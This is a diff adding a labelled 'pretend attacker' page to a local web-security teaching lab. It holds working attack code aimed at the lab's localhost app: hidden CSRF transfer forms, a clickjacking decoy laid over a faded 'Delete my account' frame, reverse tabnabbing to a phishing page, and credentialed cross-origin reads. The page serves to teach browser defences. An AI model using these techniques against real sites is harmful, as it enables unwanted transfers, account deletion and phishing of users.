@@ -1,0 +1,133 @@
+<!doctype html>
+<!--
+  😈 THE PRETEND ATTACKER SITE.
+  Open it as http://127.0.0.1:<port>/evil.html while the lab runs on http://localhost:<port>.
+  To the browser those are two different sites, so everything below is a real cross-site attack
+  against the lab. proxy.ts skips this file, so it gets none of the lab's protections.
+-->
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>FREE AIRDROP 🎁 (attacker demo)</title>
+  <style>
+    body { margin: 0; background: #1a0b0e; color: #f3e3e5; font: 15px system-ui, sans-serif; padding: 28px; }
+    h1 { color: #ff5d6c; margin: 0 0 4px; }
+    section { background: #24121a; border: 1px solid #5a222b; border-radius: 12px; padding: 18px; margin: 16px 0; }
+    section.focus { outline: 3px solid #ffc860; }
+    h2 { margin: 0 0 8px; font-size: 18px; }
+    .muted { color: #c7a6ab; font-size: 14px; }
+    button { background: #ffc860; color: #1a0b0e; border: 0; border-radius: 10px; padding: 10px 16px; font-weight: 700; font-size: 15px; cursor: pointer; margin: 4px 6px 4px 0; }
+    pre { background: #130a0d; border: 1px solid #3d1a20; border-radius: 8px; padding: 10px; white-space: pre-wrap; word-break: break-word; }
+    .frames { display: grid; grid-template-columns: 1fr 1fr; gap: 14px; }
+    .frame-box { position: relative; width: 100%; height: 200px; overflow: hidden; border: 2px dashed #5a222b; border-radius: 8px; background: #130a0d; }
+    .frame-box iframe { position: absolute; border: 0; width: 1470px; height: 900px; }
+    #blocked-frame { left: 0; top: 0; }
+    /* The real "Delete my account" button sits at (303, 216) inside the 1470px-wide framed page.
+       Shift the frame so that button lands exactly under the decoy (20, 40), same size: 251 × 67. */
+    #victim-frame { left: -283px; top: -176px; opacity: 0.15; }
+    /* pointer-events: none = clicks pass THROUGH the decoy to the invisible real button underneath. */
+    #decoy { position: absolute; left: 20px; top: 40px; width: 251px; height: 67px; pointer-events: none; font-size: 18px; }
+    .ok { color: #3ddc97; font-weight: 700; }
+    .bad { color: #ff5d6c; font-weight: 700; }
+  </style>
+</head>
+<body>
+  <h1>🎁 FREE AIRDROP: claim 500 USDC!</h1>
+  <p class="muted">This is the lab's pretend attacker site. Each section attacks your app (localhost) in a different way.</p>
+
+  <section id="tabnab-section">
+    <h2>🔗 Lesson 11: tabnabbing</h2>
+    <p id="tabnab-status" class="muted">Opened directly. (Open me from the links lesson to see the trick.)</p>
+  </section>
+
+  <section id="csrf-section">
+    <h2>🎭 Lesson 4: CSRF, hidden forms that post to your app</h2>
+    <p class="muted">Both buttons secretly submit a transfer form to localhost. Your login cookie decides what happens.</p>
+    <form id="csrf-unsafe" method="POST" target="_blank">
+      <input type="hidden" name="amount" value="500" />
+      <input type="hidden" name="to" value="the attacker" />
+      <button>🎁 Claim prize #1 (hits the UNSAFE endpoint)</button>
+    </form>
+    <form id="csrf-safe" method="POST" target="_blank">
+      <input type="hidden" name="amount" value="500" />
+      <input type="hidden" name="to" value="the attacker" />
+      <!-- no csrf field: this page can't read the victim's token -->
+      <button>🎁 Claim prize #2 (hits the SAFE endpoint)</button>
+    </form>
+  </section>
+
+  <section id="clickjacking-section">
+    <h2>🪟 Lesson 5: clickjacking, your page inside my frame</h2>
+    <div class="frames">
+      <div>
+        <p class="muted">Protected page (frame-ancestors 'none'): the browser refuses to show it.</p>
+        <div class="frame-box"><iframe id="blocked-frame" title="protected"></iframe></div>
+      </div>
+      <div>
+        <p class="muted">Frameable twin, faded under a fake button. Click the button:</p>
+        <div class="frame-box">
+          <iframe id="victim-frame" title="frameable"></iframe>
+          <button id="decoy">🎁 Claim your prize</button>
+        </div>
+        <label class="muted">Frame visibility <input id="opacity" type="range" min="0" max="100" value="15" /></label>
+      </div>
+    </div>
+  </section>
+
+  <section id="cors-section">
+    <h2>🚪 Lesson 6: CORS, trying to READ your app's API with your cookies</h2>
+    <button data-cors="open">Read /api/cors/open</button>
+    <button data-cors="reflect">Read /api/cors/reflect</button>
+    <button data-cors="strict">Read /api/cors/strict</button>
+    <pre id="cors-result">Results appear here.</pre>
+  </section>
+
+  <script>
+    // The victim app: same server, but "localhost", a different site from this "127.0.0.1" page.
+    const victim = "http://localhost:" + location.port;
+
+    // Highlight the section the lesson linked to.
+    const focus = document.getElementById(location.hash.slice(1) + "-section");
+    if (focus) { focus.classList.add("focus"); focus.scrollIntoView(); }
+
+    // ---- Lesson 11: reverse tabnabbing ----
+    if (location.hash === "#tabnab") {
+      const status = document.getElementById("tabnab-status");
+      if (window.opener) {
+        status.innerHTML = '<span class="bad">I got a handle to the tab that opened me (window.opener). In 2 seconds I swap it for a fake page. Go look!</span>';
+        setTimeout(() => { window.opener.location = location.origin + "/phish.html"; }, 2000);
+      } else {
+        status.innerHTML = '<span class="ok">window.opener is null: the link used noopener (or the page sent COOP). I can\'t touch your tab.</span>';
+      }
+    }
+
+    // ---- Lesson 4: CSRF ----
+    document.getElementById("csrf-unsafe").action = victim + "/api/csrf/transfer-unsafe";
+    document.getElementById("csrf-safe").action = victim + "/api/csrf/transfer-safe";
+
+    // ---- Lesson 5: clickjacking ----
+    document.getElementById("blocked-frame").src = victim + "/lessons/clickjacking";
+    const victimFrame = document.getElementById("victim-frame");
+    victimFrame.src = victim + "/lessons/clickjacking/frameable";
+    document.getElementById("opacity").addEventListener("input", (e) => { victimFrame.style.opacity = e.target.value / 100; });
+
+    // ---- Lesson 6: CORS ----
+    document.querySelectorAll("[data-cors]").forEach((button) => {
+      button.addEventListener("click", async () => {
+        const out = document.getElementById("cors-result");
+        const name = button.dataset.cors;
+        try {
+          // credentials: "include" asks the browser to send the victim's cookies along.
+          // Public data doesn't need cookies ("omit"); browsers refuse a "*" answer when cookies were sent.
+          const credentials = name === "open" ? "omit" : "include";
+          const res = await fetch(victim + "/api/cors/" + name, { credentials });
+          out.textContent = "/api/cors/" + name + " → I CAN READ IT:\n" + JSON.stringify(await res.json(), null, 2);
+        } catch (error) {
+          out.textContent = "/api/cors/" + name + " → BLOCKED: the browser won't let me read the answer.\n(" + error + ")\nCheck this page's Console.";
+        }
+      });
+    });
+  </script>
+</body>
+</html>
